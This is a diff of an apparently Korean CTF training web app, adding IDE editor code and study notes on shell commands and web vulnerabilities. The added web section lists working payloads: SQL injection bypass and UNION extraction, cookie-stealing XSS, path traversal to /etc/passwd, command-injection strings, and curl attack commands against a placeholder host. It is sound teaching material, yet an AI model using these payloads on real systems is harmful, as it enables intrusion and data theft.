+  function addFile(n,c){FILES.push({n,c:c||''});bp[n]=new Set();openFile(n);}
+  function newFile(){inputModal('새 파일 — 이름 입력 (예: solve.py · notes.txt)','',(raw)=>{let name=(raw||'').trim();if(!name)return;if(fileByName(name)){openFile(name);return;}
+    const e=extOf(name);if(LANGS[e]){addFile(name,'');return;}
+    showLangPick(ide.querySelector('.vsc-side .nf'),(k)=>{let nm=name;if(extOf(nm)==='')nm=name+'.'+k;if(fileByName(nm)){openFile(nm);return;}addFile(nm,TEMPLATES[k]||'');});});}
+  function showLangPick(anchor,cb){const old=ide.querySelector('.langpick');if(old)old.remove();
+    const p=document.createElement('div');p.className='langpick';p.innerHTML='<div class="hdr">언어를 선택하세요 (확장자를 인식하지 못했습니다)</div>';
+    ['py','c','js','sh','sql','html','txt'].forEach(k=>{const L=LANGS[k];const li=document.createElement('div');li.className='li';
+      li.innerHTML='<span class="dot" style="color:'+L.col+'">'+L.ic+'</span>'+L.name+'<span class="ex">.'+k+'</span>';
+      li.onclick=()=>{p.remove();cb(k);};p.appendChild(li);});
+    ide.appendChild(p);const r=anchor.getBoundingClientRect(),ir=ide.getBoundingClientRect();
+    p.style.left=Math.max(6,r.left-ir.left)+'px';p.style.top=(r.bottom-ir.top+4)+'px';
+    setTimeout(()=>{const close=(ev)=>{if(!p.contains(ev.target)){p.remove();document.removeEventListener('mousedown',close);}};document.addEventListener('mousedown',close);},0);}
+  ide.querySelector('.nf').onclick=newFile;ide.querySelector('.nf2').onclick=newFile;
+  ta.addEventListener('input',()=>{const f=fileByName(cur);if(f)f.c=ta.value;updGutter();highlight();updPos();});
+  ta.addEventListener('scroll',syncScroll);ta.addEventListener('keyup',updPos);ta.addEventListener('click',updPos);
+  ta.addEventListener('keydown',e=>{if(e.key==='Tab'){e.preventDefault();const s=ta.selectionStart;ta.value=ta.value.slice(0,s)+'    '+ta.value.slice(ta.selectionEnd);ta.selectionStart=ta.selectionEnd=s+4;const f=fileByName(cur);if(f)f.c=ta.value;updGutter();highlight();updPos();}});
+  gutter.addEventListener('click',e=>{const r=gutter.getBoundingClientRect();const y=e.clientY-r.top+gutter.scrollTop;const line=Math.floor(y/(13*1.5))+1;const b=bp[cur];if(!b)return;if(b.has(line))b.delete(line);else b.add(line);updGutter();});
+  langSeg.onclick=()=>{const f=fileByName(cur);if(!f)return;showLangPick(langSeg,(k)=>{const base=f.n.replace(/\.[^.]*$/,'');let nn=base+'.'+k;if(fileByName(nn)&&nn!==f.n)nn=base+'_'+Date.now()+'.'+k;const oldn=f.n;f.n=nn;bp[nn]=bp[oldn]||new Set();delete bp[oldn];const ti=openTabs.indexOf(oldn);if(ti>=0)openTabs[ti]=nn;cur=nn;render();});};
+  function doRun(){if(!cur)return;clearCons();dbgPanel.style.display='none';st.textContent='실행 중...';const e=langKey(cur),code=fileByName(cur).c;
+    if(e==='py')runPython(code,false);else if(e==='c')runC(code);else if(e==='js')runJS(code);else if(e==='sh')runBash(code);else if(e==='sql')runSQL(code);
+    else{w2('ⓘ 이 형식('+LANGS[e].name+')은 실행 대상이 아닙니다. Python·C·JavaScript·Shell·SQL 파일을 실행하세요.','');st.textContent='';}}
+  function doDebug(){if(!cur)return;clearCons();st.textContent='디버그 준비...';if(langKey(cur)==='py'){dbgPanel.style.display='flex';runPython(fileByName(cur).c,true);}else{dbgPanel.style.display='none';w2('ⓘ 변수 디버깅은 Python 전용입니다. 다른 언어는 ▶ 실행으로 확인하세요.','');doRun();}}
   ide.querySelector('.dstop').onclick=()=>{varsEl.innerHTML='';dbgPanel.style.display='none';};
+  render();
 
   /* ----- Python (Skulpt) ----- */
   async function runPython(code,debug){
@@ -1770,8 +1929,36 @@ const STUDY=[
 <ul>
 <li><code>echo $VAR</code> 변수값 · <code>env</code> 전체 · <code>export VAR=값</code> 설정</li>
 <li><code>whoami</code> · <code>id</code> · <code>sudo -l</code> · <code>chmod +x f</code> 실행권한 · <code>chmod 644 f</code> 숫자권한</li>
-<li>명령 연결: <code>;</code> 순차, <code>&amp;&amp;</code> 성공시, <code>|</code> 파이프</li>
+<li>명령 연결: <code>;</code> 순차, <code>&amp;&amp;</code> 성공시, <code>||</code> 실패시, <code>|</code> 파이프</li>
 </ul>
+<h4>파일·디렉터리 조작</h4>
+<ul>
+<li><code>touch f</code> 빈 파일 · <code>mkdir -p a/b/c</code> 경로째 생성 · <code>cp -r src dst</code> 복사 · <code>mv a b</code> 이동/이름변경 · <code>rm -rf d</code> 강제 삭제</li>
+<li><code>ln -s 대상 링크</code> 심볼릭 링크 · <code>chmod 4755 f</code> SUID 설정 · <code>chown user:grp f</code> 소유자 변경 · <code>umask</code> 기본 권한 마스크</li>
+<li><code>basename 경로</code> 파일명만 · <code>dirname 경로</code> 폴더만 · <code>realpath f</code> 절대경로 · <code>diff a b</code> 두 파일 차이</li>
+</ul>
+<h4>프로세스·시스템</h4>
+<ul>
+<li><code>ps aux</code> 전체 프로세스 · <code>ps -ef</code> 트리형 · <code>top</code> 실시간 · <code>kill -9 PID</code> 강제 종료 · <code>pgrep 이름</code> PID 찾기</li>
+<li><code>id</code> 내 UID/그룹 · <code>w</code>/<code>who</code> 접속자 · <code>uname -a</code> 커널 정보 · <code>df -h</code> 디스크 · <code>du -sh d</code> 폴더 크기 · <code>free -h</code> 메모리</li>
+<li><code>crontab -l</code> 예약작업 · <code>systemctl status s</code> 서비스 · <code>history</code> 명령 기록 · <code>alias ll='ls -la'</code> 단축명령</li>
+</ul>
+<h4>네트워크·전송</h4>
+<ul>
+<li><code>nmap</code> 포트스캔 · <code>nc 호스트 포트</code> 접속/배너 · <code>ping</code> 생존확인 · <code>netstat -tulpn</code> 열린 포트 · <code>ss -tlnp</code> (신형)</li>
+<li><code>curl -i URL</code> 헤더포함 · <code>wget URL</code> 다운로드 · <code>ssh user@host</code> 원격접속 · <code>scp f user@host:/경로</code> 파일전송 · <code>dig 도메인</code> DNS 조회</li>
+</ul>
+<h4>텍스트 가공 (심화)</h4>
+<ul>
+<li><code>sort -u</code> 정렬+중복제거 · <code>sort -t: -k3 -n</code> 구분자·열·숫자정렬 · <code>comm a b</code> 공통/차이 · <code>paste</code> 열 합치기</li>
+<li><code>tee f</code> 화면+파일 동시출력 · <code>xargs</code> 입력을 인자로 · <code>awk '{print $1}'</code> 열 추출(실서버) · <code>sed 's/a/b/g'</code> 치환(실서버)</li>
+<li><code>grep -E</code> 확장정규식 · <code>grep -A3 -B3</code> 앞뒤 N줄 · <code>grep -l</code> 매치된 파일명만 · <code>wc -w</code> 단어 수</li>
+</ul>
+<h4>압축·아카이브</h4>
+<ul>
+<li><code>tar -czf a.tgz d/</code> 묶기+압축 · <code>tar -xzf a.tgz</code> 풀기 · <code>gzip/gunzip</code> · <code>zip -r a.zip d/</code> · <code>unzip a.zip</code></li>
+</ul>
+<div class="warn">이 OS 셸은 <code>awk·sed·ssh·tar·top</code> 등 일부는 시뮬레이션하지 않습니다. 실제 서버에서 쓰는 명령이므로 개념으로 익혀 두고, 이 OS에서는 <code>cat·grep·cut·sort·uniq·tr·rev·strings·xxd·base64·find·nc·curl·nmap</code> 중심으로 실습하세요.</div>
 <div class="tip">이 OS 셸: 위 방향키=이전 명령, 드래그+Ctrl+C/V=복붙, <code>mkdir/touch/nano/rm</code> 로 바탕화면 폴더·메모를 직접 만들고 지울 수 있습니다(아이콘 실시간 동기화).</div>
 `},
 {id:'regex',title:'정규표현식 기초',html:`
@@ -1871,8 +2058,29 @@ const STUDY=[
 <p><code>?id=1</code>→<code>id=2</code> 로 남의 자원 접근. <b>방어</b>: 요청마다 소유권 검증.</p>
 <h4>인증/노출</h4>
 <p>쿠키 role 위조, 숨은 관리자 경로, robots.txt·.git·백업파일 노출, 헤더(X-Forwarded-For) 신뢰. <b>방어</b>: 서버측 검증, 민감 파일 비공개.</p>
+<h4>명령 주입 (Command Injection)</h4>
+<p>입력이 서버의 셸 명령에 들어갈 때. 핑 기능(<code>ping 입력</code>)에 <code>8.8.8.8; cat /etc/passwd</code> 를 넣으면 뒤 명령도 실행됩니다. <b>방어</b>: 셸 호출 금지·인자 escape.</p>
+<h4>예제 모음 (payload)</h4>
+<ul>
+<li><b>SQLi 로그인 우회</b>: <code>' OR '1'='1' -- </code> · <code>admin'-- </code> · <code>' OR 1=1#</code></li>
+<li><b>SQLi UNION 탈취</b>: <code>' UNION SELECT username,password FROM users-- </code> (열 개수는 <code>ORDER BY N</code> 로 탐색)</li>
+<li><b>SQLi 블라인드</b>: <code>' AND 1=1-- </code>(참) vs <code>' AND 1=2-- </code>(거짓) 의 응답 차이로 한 글자씩 추출</li>
+<li><b>XSS 반사/저장</b>: <code>&lt;script&gt;alert(1)&lt;/script&gt;</code> · <code>&lt;img src=x onerror=alert(document.cookie)&gt;</code> · <code>&lt;svg onload=alert(1)&gt;</code></li>
+<li><b>경로 탐색(LFI)</b>: <code>../../../../etc/passwd</code> · <code>..%2f..%2fetc%2fpasswd</code>(인코딩) · <code>....//....//etc/passwd</code>(필터 우회)</li>
+<li><b>명령 주입</b>: <code>; id</code> · <code>| whoami</code> · <code>$(cat /etc/passwd)</code> · <code>&#96;id&#96;</code> · <code>&amp;&amp; ls</code></li>
+<li><b>IDOR</b>: <code>/api/user/1001</code> → <code>1002</code> · <code>?invoice=1</code> → <code>2</code> · UUID가 아니라 순번이면 의심</li>
+<li><b>쿠키/헤더 위조</b>: <code>Cookie: role=admin</code> · <code>Cookie: isAdmin=true</code> · <code>X-Forwarded-For: 127.0.0.1</code>(내부 신뢰 우회)</li>
+<li><b>숨은 자원</b>: <code>/robots.txt</code> · <code>/.git/config</code> · <code>/backup.zip</code> · <code>/.env</code> · <code>/admin</code> · <code>/api/v1/</code></li>
+</ul>
+<h4>curl 로 직접 공격</h4>
+<ul>
+<li><code>curl "http://t/search?q=' UNION SELECT flag FROM secrets-- "</code></li>
+<li><code>curl -b "role=admin" http://t/dashboard</code> · <code>curl -H "X-Forwarded-For: 127.0.0.1" http://t/admin</code></li>
+<li><code>curl -d "user=admin'-- &amp;pass=x" http://t/login</code> · <code>curl "http://t/download?file=../../etc/passwd"</code></li>
+</ul>
 <h4>정찰 순서</h4>
-<ol class="ctf-stage"><li>robots.txt·소스보기·흔한 경로(/admin) 확인</li><li>파라미터·쿠키·헤더 바꿔 반응 관찰</li><li>fuzzer로 숨은 경로, SQLscan으로 주입 테스트</li></ol>
+<ol class="ctf-stage"><li>robots.txt·소스보기·흔한 경로(/admin,/.git) 확인</li><li>파라미터·쿠키·헤더를 하나씩 바꿔 반응(상태코드·길이·에러) 관찰</li><li>fuzzer로 숨은 경로, SQLscan으로 주입, curl 로 수동 검증</li><li>얻은 자격증명·경로로 권한 상승 또는 플래그 획득</li></ol>
+<div class="tip">7·14·23장이 웹 트랙입니다. payload는 "입력이 어디로 흘러가는가(DB/HTML/셸/파일)"를 먼저 생각하고 거기에 맞는 것을 고르세요.</div>
 `},
 {id:'websec2',title:'웹 취약점 (심화)',html:`
 <h3>한 단계 더</h3>
